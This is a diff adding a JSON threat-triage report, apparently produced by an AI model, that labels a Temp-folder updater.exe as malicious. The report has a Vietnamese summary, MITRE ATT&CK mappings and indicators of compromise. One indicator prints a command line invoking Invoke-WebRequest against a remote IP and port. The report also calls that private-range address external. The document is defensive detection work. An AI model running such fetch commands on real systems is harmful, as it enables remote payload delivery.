@@ -1,0 +1,63 @@
+{
+  "model": "gemini-3.1-flash-lite",
+  "seed_key": "DESKTOP-6QEU3ND|{34310ace-0e5b-6b04-a600-000000000d00}",
+  "seed_score": 10,
+  "usage": {
+    "input_tokens": 2483,
+    "output_tokens": 1225
+  },
+  "verdict": "malicious",
+  "confidence": "high",
+  "summary": "Tiến trình updater.exe thực thi từ thư mục Temp và kết nối mạng trái phép tới địa chỉ IP bên ngoài để thực hiện lệnh Invoke-WebRequest. Hành vi này thể hiện dấu hiệu rõ ràng của việc tải xuống mã độc hoặc thực thi lệnh từ máy chủ C2.",
+  "attack_chain": [
+    "P1 khởi chạy từ thư mục người dùng có quyền ghi (Temp).",
+    "P1 thực thi lệnh PowerShell để kết nối tới 192.168.150.1 nhằm tải xuống dữ liệu từ xa."
+  ],
+  "benign_explanations": [
+    "Không có, hành vi tự chạy từ thư mục Temp và thực hiện tải xuống tệp tin từ địa chỉ IP lạ là không bình thường đối với một trình cập nhật hợp lệ."
+  ],
+  "techniques": [
+    {
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File",
+      "evidence": "Tệp tin updater.exe được thực thi từ thư mục Temp với các tham số dòng lệnh mang tính chất độc hại."
+    },
+    {
+      "id": "T1071.001",
+      "name": "Application Layer Protocol: Web Protocols",
+      "evidence": "Sử dụng Invoke-WebRequest để thực hiện kết nối HTTP tới địa chỉ IP bên ngoài 192.168.150.1."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "Sử dụng Invoke-WebRequest để lấy nội dung từ 192.168.150.1."
+    }
+  ],
+  "iocs": [
+    {
+      "type": "file_path",
+      "value": "C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe",
+      "process": "P1",
+      "note": "Tệp thực thi chạy từ vị trí không an toàn (Temp).",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "ip",
+      "value": "192.168.150.1",
+      "process": "P1",
+      "note": "Máy chủ điều khiển (C2) từ xa.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "command_line",
+      "value": "\"C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe\" -c \"Invoke-WebRequest http://192.168.150.1:8000 -UseBasicParsing | Out-Null\"",
+      "process": "P1",
+      "note": "Câu lệnh chứa mã độc thực thi kết nối mạng.",
+      "grounded": true,
+      "specific": true
+    }
+  ],
+  "warnings": []
+}
